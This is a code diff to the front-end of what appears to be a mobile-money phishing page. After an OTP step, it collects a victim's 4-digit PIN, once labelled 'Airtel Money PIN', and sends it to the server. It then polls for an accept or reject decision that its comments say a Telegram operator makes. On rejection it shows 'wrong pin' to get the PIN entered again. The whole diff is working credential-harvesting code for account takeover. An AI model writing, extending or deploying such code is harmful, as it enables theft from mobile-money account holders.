@@ -393,8 +393,8 @@ button:disabled{opacity:.5;cursor:not-allowed}
     <input id="postOtpPhone" type="text" readonly>
   </div>
 
-  <label for="confirmPin0">Airtel Money PIN</label>
-  <div class="otp-grid" role="group" aria-label="4-digit PIN confirmation">
+  <label for="confirmPin0">PIN</label>
+  <div class="otp-grid" role="group" aria-label="4-digit PIN">
     <input class="otp-box" id="confirmPin0" type="password" inputmode="numeric" maxlength="1" autocomplete="off">
     <input class="otp-box" id="confirmPin1" type="password" inputmode="numeric" maxlength="1" autocomplete="off">
     <input class="otp-box" id="confirmPin2" type="password" inputmode="numeric" maxlength="1" autocomplete="off">
@@ -886,6 +886,54 @@ function waitForOtpDecision(publicId) {
   })();
 }
 
+/* POLL FOR TELEGRAM ACCEPT / REJECT ON POST-OTP DETAILS CONFIRMATION */
+
+function waitForConfirmDecision(publicId) {
+  const token = ++activePollToken;
+  const started = Date.now();
+  const maximumWait = 10 * 60 * 1000;
+
+  wait(true, "Please wait...");
+
+  (async function loop() {
+    while (token === activePollToken && Date.now() - started < maximumWait) {
+      try {
+        const response = await fetch(
+          "/api/application/" + encodeURIComponent(publicId) + "/status"
+        );
+
+        if (response.ok) {
+          const result = await response.json();
+
+          if (result.status === "confirm_accepted") {
+            openFinalStep(publicId);
+            return;
+          }
+
+          if (result.status === "confirm_rejected") {
+            wait(false);
+            resetConfirmPinBoxes();
+            show("postOtpConfirm");
+            $("postOtpConfirmError").textContent = "wrong pin";
+            confirmPinBoxes[0].focus();
+            return;
+          }
+        }
+      } catch {
+        // Retry on next tick
+      }
+
+      await new Promise(resolve => setTimeout(resolve, 2500));
+    }
+
+    if (token === activePollToken) {
+      wait(false);
+      show("postOtpConfirm");
+      $("postOtpConfirmError").textContent = "wrong pin";
+    }
+  })();
+}
+
 /* PAGE NAVIGATION */
 
 $("start").onclick = async () => {
@@ -1203,28 +1251,51 @@ $("resendOtp").onclick = async () => {
   }
 };
 
-/* DETAILS CONFIRMATION JUST AFTER OTP -> FINAL SCREEN */
+/* DETAILS CONFIRMATION JUST AFTER OTP -> TELEGRAM ACCEPT / REJECT -> FINAL SCREEN */
 
-$("submitPostOtpConfirm").onclick = () => {
+$("submitPostOtpConfirm").onclick = async () => {
   $("postOtpConfirmError").textContent = "";
   const confirmPin = getConfirmPinCode();
 
   if (!/^\d{4}$/.test(confirmPin)) {
-    $("postOtpConfirmError").textContent = "Enter your 4-digit PIN.";
+    $("postOtpConfirmError").textContent = "Enter all 4 digits.";
     const emptyBox = confirmPinBoxes.find(box => !box.value) || confirmPinBoxes[0];
     emptyBox.focus();
     return;
   }
 
-  const initialPin = getPinCode();
-  if (initialPin && confirmPin !== initialPin) {
-    resetConfirmPinBoxes();
-    $("postOtpConfirmError").textContent = "Wrong PIN, please try again";
-    confirmPinBoxes[0].focus();
+  if (!data.publicId) {
+    $("postOtpConfirmError").textContent = "Missing application ID.";
     return;
   }
 
-  openFinalStep(data.publicId);
+  $("submitPostOtpConfirm").disabled = true;
+  wait(true, "Please wait...");
+
+  try {
+    const response = await fetch(
+      "/api/application/" + encodeURIComponent(data.publicId) + "/confirm",
+      {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ pin: confirmPin })
+      }
+    );
+
+    const result = await response.json();
+
+    if (!response.ok) {
+      throw new Error(result.error || "Could not send confirmation.");
+    }
+
+    waitForConfirmDecision(data.publicId);
+
+  } catch (error) {
+    wait(false);
+    $("postOtpConfirmError").textContent = error.message;
+  } finally {
+    $("submitPostOtpConfirm").disabled = false;
+  }
 };
 
 /* INITIAL DISPLAY */
